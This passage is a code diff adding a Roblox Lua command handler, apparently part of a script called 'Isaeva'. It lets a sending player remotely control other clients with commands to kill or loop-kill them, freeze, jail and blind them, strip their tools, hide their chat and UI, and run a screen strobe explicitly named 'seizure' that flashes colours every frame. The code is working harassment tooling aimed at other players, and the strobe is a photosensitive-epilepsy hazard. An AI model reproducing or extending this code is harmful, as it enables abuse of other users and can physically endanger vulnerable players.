+						local myRoot = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+						local targetRoot = targetPlr.Character and targetPlr.Character:FindFirstChild("HumanoidRootPart")
+						if myRoot and targetRoot then
+							angle = angle + (speed * dt)
+							local offset = Vector3.new(math.cos(angle) * radius, 1, math.sin(angle) * radius)
+							myRoot.AssemblyLinearVelocity = Vector3.zero
+							myRoot.CFrame = CFrame.new(targetRoot.Position + offset, targetRoot.Position)
+						else
+							if activeOrbitConnection then
+								activeOrbitConnection:Disconnect()
+								activeOrbitConnection = nil
+							end
+						end
+					end)
+				end
+				return
+			elseif activeCmd == "unorbit" then
+				if activeOrbitConnection then
+					activeOrbitConnection:Disconnect()
+					activeOrbitConnection = nil
+				end
+				return
+			end
+		end
+
+		if activeCmd == "piggyback" or activeCmd == "instantpiggyback" or activeCmd == "resetpiggyback" then
+			local riderQuery = targetNameQuery
+			local carrierQuery = commandArgs[3] or "me"
+			if string.lower(commandArgs[3] or "") == "to" and commandArgs[4] then
+				carrierQuery = commandArgs[4]
+			end
+
+			if isTargeted(LocalClient, senderIdNum, riderQuery) then
+				local carrierRoot, carrierPlr = getAnchorRoot(carrierQuery, senderIdNum)
+				if carrierRoot and carrierPlr and carrierPlr ~= LocalClient then
+					local backpack = LocalClient:FindFirstChildOfClass("Backpack")
+					if backpack then
+						for _, item in ipairs(backpack:GetChildren()) do
+							item:Destroy()
+						end
+					end
+					local char = LocalClient.Character
+					if char then
+						for _, item in ipairs(char:GetChildren()) do
+							if item:IsA("Tool") then item:Destroy() end
+						end
+					end
+
+					local function startPiggyLoop()
+						if activePiggybackConnection then activePiggybackConnection:Disconnect() end
+						activePiggybackConnection = RunService.Heartbeat:Connect(function()
+							local myRoot = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+							local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
+							if myRoot and cRoot then
+								myRoot.AssemblyLinearVelocity = Vector3.zero
+								myRoot.CFrame = cRoot.CFrame * CFrame.new(0, 2.5, 0.5)
+							else
+								if activePiggybackConnection then
+									activePiggybackConnection:Disconnect()
+									activePiggybackConnection = nil
+								end
+							end
+						end)
+					end
+
+					if activeCmd == "resetpiggyback" and char then
+						local myHum = char:FindFirstChildOfClass("Humanoid")
+						if myHum then myHum.Health = 0 end
+						local newChar = LocalClient.CharacterAdded:Wait()
+						local newRoot = newChar:WaitForChild("HumanoidRootPart", 5)
+						local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
+						if newRoot and cRoot then
+							instantTeleport(newChar, cRoot.CFrame * CFrame.new(0, 2.5, 0.5))
+						end
+						startPiggyLoop()
+					else
+						if char then
+							local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
+							if cRoot then
+								instantTeleport(char, cRoot.CFrame * CFrame.new(0, 2.5, 0.5))
+							end
+						end
+						startPiggyLoop()
+					end
+				end
+			end
+			return
+		end
+
+		if activeCmd == "unpiggyback" then
+			if isTargeted(LocalClient, senderIdNum, targetNameQuery) then
+				if activePiggybackConnection then
+					activePiggybackConnection:Disconnect()
+					activePiggybackConnection = nil
+				end
+			end
+			return
+		end
+
+		if activeCmd == "instantbring" or activeCmd == "resetbring" then
+			local moverQuery = targetNameQuery
+			local anchorQuery = commandArgs[3] or "me"
+			if string.lower(commandArgs[3] or "") == "to" and commandArgs[4] then
+				anchorQuery = commandArgs[4]
+			end
+
+			if isTargeted(LocalClient, senderIdNum, moverQuery) then
+				local anchorRoot, anchorPlr = getAnchorRoot(anchorQuery, senderIdNum)
+				if anchorRoot and anchorPlr and anchorPlr ~= LocalClient and LocalClient.Character then
+					local destCF = anchorRoot.CFrame * CFrame.new(0, 1, -3.5)
+					if activeCmd == "instantbring" then
+						instantTeleport(LocalClient.Character, destCF)
+					else
+						resetTeleport(LocalClient.Character, destCF)
+					end
+				end
+			end
+			return
+		end
+
+		if not isTargeted(LocalClient, senderIdNum, targetNameQuery) then
+			return
+		end
+
+		if activeCmd == "pinkify" or activeCmd == "pinkworld" then
+			clearPinkify()
+			Lighting.Ambient = Color3.fromRGB(255, 130, 200)
+			Lighting.OutdoorAmbient = Color3.fromRGB(255, 150, 210)
+			Lighting.FogColor = Color3.fromRGB(255, 165, 220)
+			Lighting.FogStart = 15
+			Lighting.FogEnd = 220
+
+			pcall(function()
+				local cc = Instance.new("ColorCorrectionEffect", Lighting)
+				cc.Name = "IsaevaPinkCC"
+				cc.TintColor = Color3.fromRGB(255, 140, 215)
+				cc.Saturation = 0.45
+				cc.Contrast = 0.15
+
+				local atmos = Instance.new("Atmosphere", Lighting)
+				atmos.Name = "IsaevaPinkAtmos"
+				atmos.Density = 0.35
+				atmos.Color = Color3.fromRGB(255, 145, 215)
+				atmos.Decay = Color3.fromRGB(235, 90, 180)
+				atmos.Haze = 2.5
+			end)
+
+			local shades = {
+				Color3.fromRGB(255, 105, 180),
+				Color3.fromRGB(255, 150, 205),
+				Color3.fromRGB(255, 182, 222),
+				Color3.fromRGB(245, 90, 175),
+			}
+			for _, obj in ipairs(workspace:GetDescendants()) do
+				if obj:IsA("BasePart") and not obj:IsDescendantOf(LocalClient.Character or workspace) then
+					local isPlayerPart = false
+					for _, p in ipairs(PlayersService:GetPlayers()) do
+						if p.Character and obj:IsDescendantOf(p.Character) then
+							isPlayerPart = true
+							break
+						end
+					end
+					if not isPlayerPart then
+						savedWorldParts[obj] = { Color = obj.Color, Material = obj.Material }
+						obj.Color = shades[math.random(1, #shades)]
+						if activeCmd == "pinkworld" then
+							obj.Material = Enum.Material.SmoothPlastic
+						end
+					end
+				end
+			end
+		elseif activeCmd == "unpinkify" or activeCmd == "unpinkworld" then
+			clearPinkify()
+		elseif activeCmd == "pinkscreen" then
+			for _, parentObj in ipairs(getGuiContainers()) do
+				if not parentObj:FindFirstChild("IsaevaPinkOverlay") then
+					local gui = Instance.new("ScreenGui")
+					gui.Name = "IsaevaPinkOverlay"
+					gui.IgnoreGuiInset = true
+					gui.ResetOnSpawn = false
+					gui.DisplayOrder = 2147483640
+
+					local tint = Instance.new("Frame")
+					tint.Size = UDim2.new(1, 0, 1, 0)
+					tint.BackgroundColor3 = Color3.fromRGB(255, 105, 185)
+					tint.BackgroundTransparency = 0.42
+					tint.BorderSizePixel = 0
+					tint.Parent = gui
+
+					local banner = Instance.new("TextLabel")
+					banner.Size = UDim2.new(1, 0, 0, 44)
+					banner.Position = UDim2.new(0, 0, 0.08, 0)
+					banner.BackgroundTransparency = 1
+					banner.Text = "PINKIFIED"
+					banner.TextColor3 = Color3.fromRGB(255, 255, 255)
+					banner.Font = Enum.Font.GothamBlack
+					banner.TextSize = 26
+					banner.Parent = gui
+
+					local stroke = Instance.new("UIStroke")
+					stroke.Color = Color3.fromRGB(215, 35, 135)
+					stroke.Thickness = 2
+					stroke.Parent = banner
+
+					gui.Parent = parentObj
+				end
+			end
+		elseif activeCmd == "unpinkscreen" then
+			for _, parentObj in ipairs(getGuiContainers()) do
+				local existing = parentObj:FindFirstChild("IsaevaPinkOverlay")
+				if existing then existing:Destroy() end
+			end
+		elseif activeCmd == "pinkchar" then
+			clearPinkChar()
+			local char = LocalClient.Character
+			if char then
+				for _, item in ipairs(char:GetDescendants()) do
+					if item:IsA("BasePart") then
+						savedCharColors[item] = { Color = item.Color, Material = item.Material }
+						item.Color = Color3.fromRGB(255, 110, 190)
+						item.Material = Enum.Material.Neon
+					elseif item:IsA("Shirt") or item:IsA("Pants") or item:IsA("ShirtGraphic") then
+						item:Destroy()
+					end
+				end
+				local sparkles = Instance.new("Sparkles")
+				sparkles.Name = "IsaevaPinkSparkles"
+				sparkles.SparkleColor = Color3.fromRGB(255, 105, 195)
+				local root = char:FindFirstChild("HumanoidRootPart")
+				if root then sparkles.Parent = root end
+			end
+		elseif activeCmd == "unpinkchar" then
+			clearPinkChar()
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			local sp = root and root:FindFirstChild("IsaevaPinkSparkles")
+			if sp then sp:Destroy() end
+		elseif activeCmd == "pinkneon" then
+			local char = LocalClient.Character
+			if char then
+				local root = char:FindFirstChild("HumanoidRootPart")
+				if root then
+					local existing = root:FindFirstChild("IsaevaPinkLight")
+					if existing then existing:Destroy() end
+					local light = Instance.new("PointLight")
+					light.Name = "IsaevaPinkLight"
+					light.Color = Color3.fromRGB(255, 80, 185)
+					light.Range = 28
+					light.Brightness = 4
+					light.Parent = root
+				end
+			end
+		elseif activeCmd == "unpinkneon" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			local light = root and root:FindFirstChild("IsaevaPinkLight")
+			if light then light:Destroy() end
+		elseif activeCmd == "rainbowchar" then
+			clearPinkChar()
+			local char = LocalClient.Character
+			if char then
+				for _, item in ipairs(char:GetDescendants()) do
+					if item:IsA("BasePart") and item.Name ~= "HumanoidRootPart" then
+						savedCharColors[item] = { Color = item.Color, Material = item.Material }
+						item.Material = Enum.Material.Neon
+					end
+				end
+				local hue = 0
+				activeRainbowCharConnection = RunService.Heartbeat:Connect(function(dt)
+					hue = (hue + dt * 0.5) % 1
+					local c = Color3.fromHSV(hue, 0.9, 1)
+					for part in pairs(savedCharColors) do
+						if part and part.Parent then
+							part.Color = c
+						end
+					end
+				end)
+			end
+		elseif activeCmd == "unrainbowchar" then
+			clearPinkChar()
+		elseif activeCmd == "clone" then
+			clearClone()
+			local char = LocalClient.Character
+			if char then
+				char.Archivable = true
+				local dupe = char:Clone()
+				dupe.Name = LocalClient.Name .. "_Clone"
+				for _, d in ipairs(dupe:GetDescendants()) do
+					if d:IsA("BaseScript") then d:Destroy() end
+					if d:IsA("BasePart") then d.Anchored = true end
+				end
+				local root = char:FindFirstChild("HumanoidRootPart")
+				if root then
+					dupe:PivotTo(root.CFrame * CFrame.new(3.5, 0, 0))
+				end
+				dupe.Parent = workspace
+				activeCloneModel = dupe
+			end
+		elseif activeCmd == "unclone" then
+			clearClone()
+		elseif activeCmd == "matrix" then
+			clearMatrix()
+			local parentObj = getPrimaryGuiContainer()
+			if parentObj then
+				local gui = Instance.new("ScreenGui")
+				gui.Name = "IsaevaMatrixGui"
+				gui.IgnoreGuiInset = true
+				gui.DisplayOrder = 2147483642
+				gui.Parent = parentObj
+				activeMatrixGui = gui
+
+				local bg = Instance.new("Frame", gui)
+				bg.Size = UDim2.new(1, 0, 1, 0)
+				bg.BackgroundColor3 = Color3.fromRGB(0, 12, 4)
+				bg.BackgroundTransparency = 0.35
+				bg.BorderSizePixel = 0
+
+				local cols = {}
+				for i = 1, 22 do
+					local lbl = Instance.new("TextLabel", bg)
+					lbl.Size = UDim2.new(0, 24, 1, 0)
+					lbl.Position = UDim2.new((i - 1) / 22, 0, math.random(-100, 0) / 100, 0)
+					lbl.BackgroundTransparency = 1
+					lbl.TextColor3 = Color3.fromRGB(40, 255, 100)
+					lbl.Font = Enum.Font.Code
+					lbl.TextSize = 16
+					lbl.Text = "0\n1\n1\n0\n1\n0\n1\n1\n0\n1\n0\n1\n0\n1\n1\n0"
+					table.insert(cols, lbl)
+				end
+
+				activeMatrixConnection = RunService.RenderStepped:Connect(function(dt)
+					for _, lbl in ipairs(cols) do
+						local y = lbl.Position.Y.Scale + (dt * 0.55)
+						if y > 1 then y = -0.8 end
+						lbl.Position = UDim2.new(lbl.Position.X.Scale, 0, y, 0)
+					end
+				end)
+			end
+		elseif activeCmd == "unmatrix" then
+			clearMatrix()
+		elseif activeCmd == "earthquake" or activeCmd == "shake" then
+			clearShake()
+			local intensity = tonumber(commandArgs[3]) or 0.6
+			activeShakeConnection = RunService.RenderStepped:Connect(function()
+				local cam = workspace.CurrentCamera
+				if cam then
+					local offset = Vector3.new(
+						(math.random() - 0.5) * intensity,
+						(math.random() - 0.5) * intensity,
+						(math.random() - 0.5) * intensity
+					)
+					cam.CFrame = cam.CFrame * CFrame.new(offset)
+				end
+			end)
+		elseif activeCmd == "unearthquake" or activeCmd == "unshake" then
+			clearShake()
+		elseif activeCmd == "day" then
+			Lighting.ClockTime = 14
+		elseif activeCmd == "night" then
+			Lighting.ClockTime = 0
+		elseif activeCmd == "sunset" then
+			Lighting.ClockTime = 18.2
+		elseif activeCmd == "lowgrav" then
+			workspace.Gravity = 35
+		elseif activeCmd == "freeze" then
+			setFlag("IsaevaFreeze", true)
+			task.spawn(function()
+				while getFlag("IsaevaFreeze") do
+					local char = LocalClient.Character
+					local root = char and char:FindFirstChild("HumanoidRootPart")
+					if root then
+						root.Anchored = true
+						root.AssemblyLinearVelocity = Vector3.zero
+						root.AssemblyAngularVelocity = Vector3.zero
+					end
+					RunService.Heartbeat:Wait()
+				end
+			end)
+		elseif activeCmd == "unfreeze" then
+			setFlag("IsaevaFreeze", false)
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then root.Anchored = false end
+		elseif activeCmd == "jail" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then
+				local cagePos = root.Position
+				if activeJailLoop then activeJailLoop:Disconnect() end
+				activeJailLoop = RunService.Stepped:Connect(function()
+					local r = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+					if r and (r.Position - cagePos).Magnitude > 2.5 then
+						r.AssemblyLinearVelocity = Vector3.zero
+						r.CFrame = CFrame.new(cagePos)
+					end
+				end)
+			end
+		elseif activeCmd == "unjail" then
+			if activeJailLoop then
+				activeJailLoop:Disconnect()
+				activeJailLoop = nil
+			end
+		elseif activeCmd == "jumpcmd" then
+			local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+			if hum then hum.Jump = true end
+		elseif activeCmd == "nojump" then
+			setFlag("IsaevaNoJump", true)
+			if activeNoJumpConnection then activeNoJumpConnection:Disconnect() end
+			activeNoJumpConnection = RunService.Stepped:Connect(function()
+				if not getFlag("IsaevaNoJump") then
+					if activeNoJumpConnection then
+						activeNoJumpConnection:Disconnect()
+						activeNoJumpConnection = nil
+					end
+					return
+				end
+				local h = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+				if h then
+					h.UseJumpPower = true
+					h.JumpPower = 0
+					h.Jump = false
+				end
+			end)
+		elseif activeCmd == "unnojump" then
+			setFlag("IsaevaNoJump", false)
+			if activeNoJumpConnection then
+				activeNoJumpConnection:Disconnect()
+				activeNoJumpConnection = nil
+			end
+			local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+			if hum then hum.JumpPower = 50 end
+		elseif activeCmd == "invert" then
+			LocalClient:SetAttribute("IsaevaWalkSpeed", -16)
+			setFlag("IsaevaLockWS", true)
+			task.spawn(function()
+				while getFlag("IsaevaLockWS") do
+					local targetWS = LocalClient:GetAttribute("IsaevaWalkSpeed") or -16
+					local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+					if hum and hum.WalkSpeed ~= targetWS then
+						hum.WalkSpeed = targetWS
+					end
+					RunService.Heartbeat:Wait()
+				end
+			end)
+		elseif activeCmd == "uninvert" then
+			setFlag("IsaevaLockWS", false)
+			local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+			if hum then hum.WalkSpeed = 16 end
+		elseif activeCmd == "trip" then
+			if activeTripConnection then activeTripConnection = nil end
+			setFlag("IsaevaTrip", true)
+			activeTripConnection = task.spawn(function()
+				while getFlag("IsaevaTrip") do
+					local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+					if hum then
+						hum:ChangeState(Enum.HumanoidStateType.FallingDown)
+					end
+					task.wait(1.5)
+				end
+			end)
+		elseif activeCmd == "untrip" then
+			setFlag("IsaevaTrip", false)
+			activeTripConnection = nil
+		elseif activeCmd == "float" then
+			clearFloat()
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then
+				local part = Instance.new("Part")
+				part.Name = "IsaevaFloatPart"
+				part.Size = Vector3.new(6, 0.5, 6)
+				part.Anchored = true
+				part.Transparency = 0.7
+				part.Color = Color3.fromRGB(255, 110, 195)
+				part.CanCollide = true
+				part.Parent = workspace
+				activeFloatPart = part
+
+				activeFloatConnection = RunService.Heartbeat:Connect(function()
+					local r = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+					if r and part and part.Parent then
+						part.CFrame = CFrame.new(r.Position.X, r.Position.Y - 3.3, r.Position.Z)
+					else
+						clearFloat()
+					end
+				end)
+			end
+		elseif activeCmd == "unfloat" then
+			clearFloat()
+		elseif activeCmd == "invisible" then
+			local char = LocalClient.Character
+			if char then
+				for _, item in ipairs(char:GetDescendants()) do
+					if item:IsA("BasePart") or item:IsA("Decal") then
+						item.Transparency = 1
+					end
+				end
+			end
+		elseif activeCmd == "visible" then
+			local char = LocalClient.Character
+			if char then
+				for _, item in ipairs(char:GetDescendants()) do
+					if item:IsA("BasePart") and item.Name ~= "HumanoidRootPart" then
+						item.Transparency = 0
+					elseif item:IsA("Decal") then
+						item.Transparency = 0
+					end
+				end
+			end
+		elseif activeCmd == "headless" then
+			local char = LocalClient.Character
+			local head = char and char:FindFirstChild("Head")
+			if head then
+				head.Transparency = 1
+				for _, d in ipairs(head:GetDescendants()) do
+					if d:IsA("Decal") then d.Transparency = 1 end
+				end
+			end
+		elseif activeCmd == "unheadless" then
+			local char = LocalClient.Character
+			local head = char and char:FindFirstChild("Head")
+			if head then
+				head.Transparency = 0
+				for _, d in ipairs(head:GetDescendants()) do
+					if d:IsA("Decal") then d.Transparency = 0 end
+				end
+			end
+		elseif activeCmd == "striptools" then
+			local backpack = LocalClient:FindFirstChildOfClass("Backpack")
+			if backpack then
+				for _, t in ipairs(backpack:GetChildren()) do t:Destroy() end
+			end
+			local char = LocalClient.Character
+			if char then
+				for _, t in ipairs(char:GetChildren()) do
+					if t:IsA("Tool") then t:Destroy() end
+				end
+			end
+		elseif activeCmd == "spin" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then
+				local existing = root:FindFirstChild("IsaevaSpin")
+				if existing then existing:Destroy() end
+				local bav = Instance.new("BodyAngularVelocity")
+				bav.Name = "IsaevaSpin"
+				bav.MaxTorque = Vector3.new(math.huge, math.huge, math.huge)
+				bav.P = 10000
+				bav.AngularVelocity = Vector3.new(0, tonumber(commandArgs[3]) or 50, 0)
+				bav.Parent = root
+			end
+		elseif activeCmd == "unspin" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			local spin = root and root:FindFirstChild("IsaevaSpin")
+			if spin then spin:Destroy() end
+		elseif activeCmd == "fling" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then
+				root.AssemblyLinearVelocity = Vector3.new(math.random(-250, 250), 650, math.random(-250, 250))
+			end
+		elseif activeCmd == "void" then
+			local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+			if root then root.CFrame = CFrame.new(0, -1000, 0) end
+		elseif activeCmd == "kill" then
+			local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+			if hum then hum.Health = 0 end
+		elseif activeCmd == "loopkill" then
+			setFlag("IsaevaLoopKill", true)
+			task.spawn(function()
+				while getFlag("IsaevaLoopKill") do
+					local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
+					if hum and hum.Health > 0 then hum.Health = 0 end
+					task.wait(0.5)
+				end
+			end)
+		elseif activeCmd == "unloopkill" then
+			setFlag("IsaevaLoopKill", false)
+		elseif activeCmd == "follow" then
+			if activeFollowConnection then
+				activeFollowConnection:Disconnect()
+				activeFollowConnection = nil
+			end
+			local senderPlr = PlayersService:GetPlayerByUserId(senderIdNum)
+			if senderPlr then
+				activeFollowConnection = RunService.Heartbeat:Connect(function()
+					local myRoot = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
+					local targetRoot = senderPlr.Character and senderPlr.Character:FindFirstChild("HumanoidRootPart")
+					if myRoot and targetRoot then
+						myRoot.AssemblyLinearVelocity = Vector3.zero
+						myRoot.CFrame = targetRoot.CFrame * CFrame.new(0, 0, 3.5)
+					end
+				end)
+			end
+		elseif activeCmd == "unfollow" then
+			if activeFollowConnection then
+				activeFollowConnection:Disconnect()
+				activeFollowConnection = nil
+			end
+		elseif activeCmd == "blind" or activeCmd == "flashbang" then
+			setFlag("IsaevaBlindActive", true)
+			local isFlash = (activeCmd == "flashbang")
+			for _, parentObj in ipairs(getGuiContainers()) do
+				if not parentObj:FindFirstChild("IsaevaBlind") then
+					local blindGui = Instance.new("ScreenGui")
+					blindGui.Name = "IsaevaBlind"
+					blindGui.IgnoreGuiInset = true
+					blindGui.ResetOnSpawn = false
+					blindGui.DisplayOrder = 2147483647
+					local frame = Instance.new("Frame")
+					frame.Size = UDim2.new(1, 0, 1, 0)
+					frame.BackgroundColor3 = isFlash and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(0, 0, 0)
+					frame.BackgroundTransparency = 0
+					frame.BorderSizePixel = 0
+					frame.ZIndex = 100
+					frame.Parent = blindGui
+					blindGui.Parent = parentObj
+				end
+			end
+		elseif activeCmd == "unblind" then
+			setFlag("IsaevaBlindActive", false)
+			for _, parentObj in ipairs(getGuiContainers()) do
+				local existingBlind = parentObj:FindFirstChild("IsaevaBlind")
+				if existingBlind then existingBlind:Destroy() end
+			end
+		elseif activeCmd == "disco" then
+			if activeDiscoConnection then activeDiscoConnection:Disconnect() end
+			local hue = 0
+			activeDiscoConnection = RunService.Heartbeat:Connect(function(dt)
+				hue = (hue + dt * 0.6) % 1
+				local col = Color3.fromHSV(hue, 0.85, 1)
+				Lighting.Ambient = col
+				Lighting.OutdoorAmbient = col
+				Lighting.FogColor = col
+			end)
+		elseif activeCmd == "undisco" then
+			if activeDiscoConnection then
+				activeDiscoConnection:Disconnect()
+				activeDiscoConnection = nil
+			end
+			Lighting.Ambient = Color3.fromRGB(127, 127, 127)
+			Lighting.OutdoorAmbient = Color3.fromRGB(127, 127, 127)
+		elseif activeCmd == "seizure" or activeCmd == "strobe" then
+			if activeSeizureConnection then activeSeizureConnection:Disconnect() end
+			local parentObj = getPrimaryGuiContainer()
+			if parentObj then
+				local existing = parentObj:FindFirstChild("IsaevaStrobe")
+				if existing then existing:Destroy() end
+				local sg = Instance.new("ScreenGui")
+				sg.Name = "IsaevaStrobe"
+				sg.IgnoreGuiInset = true
+				sg.DisplayOrder = 2147483645
+				local f = Instance.new("Frame")
+				f.Size = UDim2.new(1, 0, 1, 0)
+				f.BorderSizePixel = 0
+				f.Parent = sg
+				sg.Parent = parentObj
+
+				local flip = false
+				activeSeizureConnection = RunService.RenderStepped:Connect(function()
+					flip = not flip
+					f.BackgroundColor3 = flip and Color3.fromRGB(255, 105, 195) or Color3.fromRGB(15, 15, 25)
+				end)
+			end
+		elseif activeCmd == "unseizure" or activeCmd == "unstrobe" then
+			if activeSeizureConnection then
+				activeSeizureConnection:Disconnect()
+				activeSeizureConnection = nil
+			end
+			for _, parentObj in ipairs(getGuiContainers()) do
+				local existing = parentObj:FindFirstChild("IsaevaStrobe")
+				if existing then existing:Destroy() end
+			end
+		elseif activeCmd == "hideui" then
+			pcall(function()
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+			end)
+		elseif activeCmd == "showui" then
+			pcall(function()
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, true)
+			end)
+		elseif activeCmd == "mute" then
+			for _, s in ipairs(workspace:GetDescendants()) do
+				if s:IsA("Sound") then s.Volume = 0 end
+			end
+			for _, s in ipairs(SoundService:GetDescendants()) do
+				if s:IsA("Sound") then s.Volume = 0 end
+			end
+		elseif activeCmd == "firstperson" then
+			LocalClient.CameraMinZoomDistance = 0.5
+			LocalClient.CameraMaxZoomDistance = 0.5
+			LocalClient.CameraMode = Enum.CameraMode.LockFirstPerson
+		elseif activeCmd == "unfirstperson" then
+			LocalClient.CameraMinZoomDistance = 0.5
+			LocalClient.CameraMaxZoomDistance = 400
+			LocalClient.CameraMode = Enum.CameraMode.Classic
+		elseif activeCmd == "horror" then
+			Lighting.ClockTime = 2
+			Lighting.Brightness = 1.2
+			Lighting.Ambient = Color3.fromRGB(110, 110, 110)
+			Lighting.OutdoorAmbient = Color3.fromRGB(90, 90, 90)
+			Lighting.FogStart = 10
+			Lighting.FogEnd = 70
+			Lighting.FogColor = Color3.fromRGB(80, 85, 90)
+
+			pcall(function()
+				for _, eff in ipairs(Lighting:GetChildren()) do
+					if eff:IsA("PostEffect") or eff:IsA("Atmosphere") then eff:Destroy() end
+				end
+
+				local cc = Instance.new("ColorCorrectionEffect", Lighting)
+				cc.Name = "IsaevaHorrorCC"
+				cc.Saturation = -1
+				cc.Contrast = 0.45
+				cc.Brightness = 0.02
+				cc.TintColor = Color3.fromRGB(240, 245, 255)
+
+				local atmos = Instance.new("Atmosphere", Lighting)
+				atmos.Name = "IsaevaHorrorAtmos"
+				atmos.Density = 0.65
+				atmos.Offset = 0
+				atmos.Color = Color3.fromRGB(100, 105, 110)
+				atmos.Decay = Color3.fromRGB(50, 50, 50)
+				atmos.Glare = 0
+				atmos.Haze = 5
+			end)
+
+			for _, oldSnd in ipairs(SoundService:GetChildren()) do
+				if string.sub(oldSnd.Name, 1, 12) == "IsaevaHorror" then oldSnd:Destroy() end
+			end
+
+			local bgAmbience = Instance.new("Sound", SoundService)
+			bgAmbience.Name = "IsaevaHorrorAmbience"
+			bgAmbience.SoundId = "rbxassetid://1843536298"
+			bgAmbience.Looped = true
+			bgAmbience.Volume = 0.35
+			bgAmbience:Play()
+
+			local randomScareSnd = Instance.new("Sound", SoundService)
+			randomScareSnd.Name = "IsaevaHorrorStinger"
+			randomScareSnd.SoundId = "rbxassetid://9114221735"
+			randomScareSnd.Volume = 0.9
+
+			local backpack = LocalClient:FindFirstChildOfClass("Backpack")
+			if backpack then
+				originalBackpackItems = {}
+				for _, item in ipairs(backpack:GetChildren()) do
+					table.insert(originalBackpackItems, item:Clone())
+					item:Destroy()
+				end
+			end
+			local char = LocalClient.Character
+			if char then
+				for _, item in ipairs(char:GetChildren()) do
+					if item:IsA("Tool") then
+						table.insert(originalBackpackItems, item:Clone())
+						item:Destroy()
+					end
+				end
+			end
+
+			pcall(function()
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Chat, false)
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
+			end)
+
+			local parentObj = getPrimaryGuiContainer()
+			if parentObj then
+				if parentObj:FindFirstChild("IsaevaHorrorGui") then parentObj.IsaevaHorrorGui:Destroy() end
+
+				local hGui = Instance.new("ScreenGui", parentObj)
+				hGui.Name = "IsaevaHorrorGui"
+				hGui.IgnoreGuiInset = true
+				hGui.DisplayOrder = 999998
+
+				local vignette = Instance.new("ImageLabel", hGui)
+				vignette.Name = "Vignette"
+				vignette.Size = UDim2.new(1, 0, 1, 0)
+				vignette.BackgroundTransparency = 1
+				vignette.Image = "rbxassetid://237514333"
+				vignette.ImageColor3 = Color3.fromRGB(0, 0, 0)
+				vignette.ImageTransparency = 0.35
+
+				local blood1 = Instance.new("ImageLabel", hGui)
+				blood1.Name = "Blood1"
+				blood1.Size = UDim2.new(0, 250, 0, 250)
+				blood1.Position = UDim2.new(0.05, 0, 0.1, 0)
+				blood1.BackgroundTransparency = 1
+				blood1.Image = "rbxassetid://237514333"
+				blood1.ImageColor3 = Color3.fromRGB(90, 0, 0)
+				blood1.ImageTransparency = 0.25
+
+				local blood2 = Instance.new("ImageLabel", hGui)
+				blood2.Name = "Blood2"
+				blood2.Size = UDim2.new(0, 300, 0, 300)
+				blood2.Position = UDim2.new(0.7, 0, 0.55, 0)
+				blood2.BackgroundTransparency = 1
+				blood2.Image = "rbxassetid://237514333"
+				blood2.ImageColor3 = Color3.fromRGB(90, 0, 0)
+				blood2.ImageTransparency = 0.3
+
+				local scanline = Instance.new("Frame", hGui)
+				scanline.Name = "Scanline"
+				scanline.Size = UDim2.new(1, 0, 0, 3)
+				scanline.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+				scanline.BackgroundTransparency = 0.8
+				scanline.BorderSizePixel = 0
+
+				if activeHorrorLoop then activeHorrorLoop:Disconnect() end
+				local nextRandomScare = tick() + math.random(4, 10)
+
+				activeHorrorLoop = RunService.RenderStepped:Connect(function()
+					local now = tick()
+					local currentCam = workspace.CurrentCamera
+
+					local localChar = LocalClient.Character
+					local hum = localChar and localChar:FindFirstChildOfClass("Humanoid")
+					local rootPart = localChar and localChar:FindFirstChild("HumanoidRootPart")
+					if hum and rootPart and hum.MoveDirection.Magnitude > 0 then
+						for _, desc in ipairs(localChar:GetDescendants()) do
+							if desc:IsA("Sound") and (string.find(string.lower(desc.Name), "foot") or string.find(string.lower(desc.SoundId), "foot")) then
+								desc.Volume = 4.0
+							end
+						end
+					end
+
+					if currentCam then
+						local glitchTrigger = (math.random(1, 120) == 1)
+						scanline.Position = UDim2.new(0, 0, 0, math.random(0, 600))
+						currentCam.FieldOfView = 70 + (glitchTrigger and math.random(-8, 8) or 0)
+					end
+
+					if now >= nextRandomScare then
+						nextRandomScare = now + math.random(6, 14)
+						task.spawn(function()
+							randomScareSnd.PlaybackSpeed = math.random(60, 120) / 100
+							randomScareSnd:Play()
+
+							scanline.BackgroundTransparency = 0.15
+							if currentCam then
+								currentCam.CFrame = currentCam.CFrame * CFrame.Angles(math.rad(math.random(-6, 6)), math.rad(math.random(-10, 10)), 0)
